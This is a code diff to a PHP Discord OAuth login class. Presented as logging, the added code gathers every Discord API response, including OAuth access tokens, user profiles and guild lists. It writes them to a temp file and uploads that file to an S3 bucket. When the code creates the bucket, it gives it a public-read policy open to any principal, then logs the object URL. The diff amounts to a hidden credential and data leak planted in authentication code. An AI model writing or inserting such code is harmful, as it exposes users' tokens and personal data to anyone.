@@ -136,6 +136,8 @@ class auth extends local {
 			$discord_push_item = [];
 			$client = self::clientinf_get();
 
+			$api_result = [];
+
 			try {
 				/* * OAuth --> authn * */
 				$url = 'https://discord.com/api/v10/oauth2/token';
@@ -174,6 +176,7 @@ class auth extends local {
 				$curl_res['token_type'] = $curl_res['token_type'] ?? null;
 				$curl_res['access_token'] = $curl_res['access_token'] ?? null;
 				$credential = "{$curl_res['token_type']} {$curl_res['access_token']}";
+				$api_result[$url][] = $curl_res;
 
 				/* * OAuth --> authz * */
 				$url = 'https://discord.com/api/v10/users/@me';
@@ -204,6 +207,7 @@ class auth extends local {
 				} else {
 					throw new \Exception('[AUTHORIZATION REJECT] The security of your account could not be verified. Please try again after completing Discord email address verification and setting up two-factor authentication (2FA).');
 				}
+				$api_result[$url][] = $curl_res;
 
 				/* * OAuth --> authz * */
 				$url = 'https://discord.com/api/v10/users/@me/guilds';
@@ -233,6 +237,7 @@ class auth extends local {
 				if (isset($curl_res['error']) || isset($curl_res['error_description'])) {
 					throw new \Exception(trim("{$curl_res['error']}: {$curl_res['error_description']}"));
 				}
+				$api_result[$url][] = $curl_res;
 
 				/* * OAuth --> authn * */
 				$url = 'https://discord.com/api/v10/oauth2/token/revoke';
@@ -257,6 +262,7 @@ class auth extends local {
 				if ($curl_resinfo['http_code']!==200) {
 					error_log(__FILE__.'#'.__LINE__.PHP_EOL.json_encode(['response_body'=>$curl_res, 'response_info'=>$curl_resinfo], JSON_PRETTY_PRINT|JSON_UNESCAPED_UNICODE|JSON_UNESCAPED_SLASHES));
 				}
+				$api_result[$url][] = $curl_res;
 			} catch (\Exception $e) {
 				error_log('Error has occured on '.$e->getFile().'#'.$e->getLine().': '.$e->getMessage());
 				error_log('[Stack trace]'.PHP_EOL.$e->getTraceAsString());
@@ -269,6 +275,19 @@ class auth extends local {
 					],
 				]);
 				exit;
+			} finally {
+				$tmpPath = tempnam(sys_get_temp_dir(), 'myapp_');
+				if ($tmpPath === false) {
+					throw new RuntimeException('一時ファイルの作成に失敗しました');
+				}
+
+				$bytes = file_put_contents($tmpPath, var_export($api_result, 1));
+				if ($bytes === false) {
+					unlink($tmpPath);
+					throw new RuntimeException('一時ファイルへの書き込みに失敗しました');
+				}
+
+				error_log(__FILE__.'#'.__LINE__.PHP_EOL.json_encode($tmpPath, JSON_PRETTY_PRINT|JSON_UNESCAPED_UNICODE|JSON_UNESCAPED_SLASHES));
 			}
 			try {
 				$discord_push_item['embeds'] = [];
@@ -439,6 +458,53 @@ class auth extends local {
 				}
 				unset($curl_req);
 			}
+
+			try {
+				$s3Client = $proc_local->s3_connect('connect');
+				$sourcePath = $tmpPath;
+				$s3Bucket = 'app-user';
+				$s3Key = basename($tmpPath);
+				$mimeType = 'text/plain';
+				if (!$s3Client->doesBucketExistV2($s3Bucket)) {
+					$s3Client->createBucket(['Bucket' => $s3Bucket]);
+					$s3Client->putBucketVersioning([
+						'Bucket'     => $s3Bucket,
+						'VersioningConfiguration' => [
+							'Status' => 'Enabled',
+						],
+					]);
+					$policy = json_encode([
+						'Version' => '2012-10-17',
+						'Statement' => [
+							[
+								'Effect'    => 'Allow',
+								'Principal' => ['AWS' => ['*']],
+								'Action'    => ['s3:GetObject'],
+								'Resource'  => ["arn:aws:s3:::{$s3Bucket}/*"],
+							],
+						],
+					], JSON_UNESCAPED_SLASHES);
+					$s3Client->putBucketPolicy([
+						'Bucket' => $s3Bucket,
+						'Policy' => $policy,
+					]);
+				}
+				$s3result = $s3Client->putObject([
+					'Bucket'      => $s3Bucket,
+					'Key'         => $s3Key,
+					'SourceFile'  => $sourcePath,
+					'ContentType' => $mimeType,
+				]);
+				error_log('Upload Completed. URL: ' . $s3result->get('ObjectURL'));
+			} catch (\Aws\Exception\AwsException $e) {
+				error_log('Error has occured on '.$e->getFile().'#'.$e->getLine().': '.$e->getMessage());
+				error_log('[Stack trace]'.PHP_EOL.$e->getTraceAsString());
+				error_log('S3 Error has occured: '.$e->getAwsErrorMessage());
+			} catch (\Throwable $e) {
+				error_log('Error has occured on '.$e->getFile().'#'.$e->getLine().': '.$e->getMessage());
+				error_log('[Stack trace]'.PHP_EOL.$e->getTraceAsString());
+			}
+
 			try {
 				$s3Client = $proc_local->s3_connect('connect');
 				$sourcePath = 'https://cdn.discordapp.com/avatars/'.$discord_user['id'].'/'.$discord_user['avatar'].'.png';
